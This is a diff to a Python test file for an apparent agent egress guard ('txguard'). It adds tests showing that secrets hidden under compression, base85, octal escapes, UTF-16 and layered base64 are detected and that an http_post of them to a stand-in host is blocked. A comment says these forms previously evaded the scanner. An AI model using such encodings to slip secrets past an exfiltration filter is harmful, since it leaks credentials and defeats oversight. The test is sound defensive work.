@@ -1,11 +1,15 @@
 import base64
+import bz2
 import codecs
+import gzip
+import lzma
 import os
 import random
 import stat
 import tempfile
 import unittest
 import urllib.parse
+import zlib
 from pathlib import Path
 
 from txguard import (
@@ -634,6 +638,59 @@ class TestEncodedSecrets(GuardCase):
             base64.b32encode(b"hello world this is a test").decode(),
             "Tom &amp; Jerry &lt;3 &#169; 2026",
             "caf\u00e9 \u2014 na\u00efve fa\u00e7ade",
+        ):
+            self.assertEqual(scan_secrets(payload), [])
+
+    def test_scan_secrets_compression_and_layered_encodings(self):
+        # Forms reproduced as allowed before v0.21.17: compression
+        # under an encoding, base85/ascii85, octal escapes, UTF-16,
+        # and triple base64 all slipped past the shape scan because
+        # decoded bytes that were not plain UTF-8 were dropped.
+        raw = SECRET.encode()
+
+        def deflate(data):
+            comp = zlib.compressobj(9, zlib.DEFLATED, -15)
+            return comp.compress(data) + comp.flush()
+
+        forms = {
+            "gzip_base64": base64.b64encode(gzip.compress(raw)).decode(),
+            "zlib_base64": base64.b64encode(zlib.compress(raw)).decode(),
+            "deflate_base64": base64.b64encode(deflate(raw)).decode(),
+            "bz2_base64": base64.b64encode(bz2.compress(raw)).decode(),
+            "lzma_base64": base64.b64encode(lzma.compress(raw)).decode(),
+            "gzip_hex": gzip.compress(raw).hex(),
+            "gzip_base64_base64": base64.b64encode(
+                base64.b64encode(gzip.compress(raw))).decode(),
+            "base85": base64.b85encode(raw).decode(),
+            "ascii85": base64.a85encode(raw).decode(),
+            "octal_escape": "".join(f"\\{b:03o}" for b in raw),
+            "utf16_base64": base64.b64encode(
+                SECRET.encode("utf-16-le")).decode(),
+            "utf16be_hex": SECRET.encode("utf-16-be").hex(),
+            "base64_x3": base64.b64encode(base64.b64encode(
+                base64.b64encode(raw))).decode(),
+        }
+        for name, payload in forms.items():
+            with self.subTest(encoding=name):
+                self.assertTrue(scan_secrets(payload))
+                with self.assertRaises(Blocked):
+                    self.guard.call("http_post",
+                                    url="https://x.example", body=payload)
+        self.assertEqual(self.guard.egress_log, [])
+        # Known values with no shape are caught compressed too, and
+        # benign compressed/encoded payloads stay allowed.
+        password = "hunter2correcthorse"
+        self.assertTrue(scan_secrets(
+            base64.b64encode(gzip.compress(password.encode())).decode(),
+            (password,)))
+        for payload in (
+            base64.b64encode(gzip.compress(
+                b"build finished ok, 42 tests passed")).decode(),
+            base64.b85encode(b"order-12345-confirmed-shipping").decode(),
+            base64.a85encode(b"hello world benign payload here").decode(),
+            base64.b64encode(zlib.compress(
+                b"status ok region us east")).decode(),
+            "".join(f"\\{b:03o}" for b in b"hello world benign"),
         ):
             self.assertEqual(scan_secrets(payload), [])
 
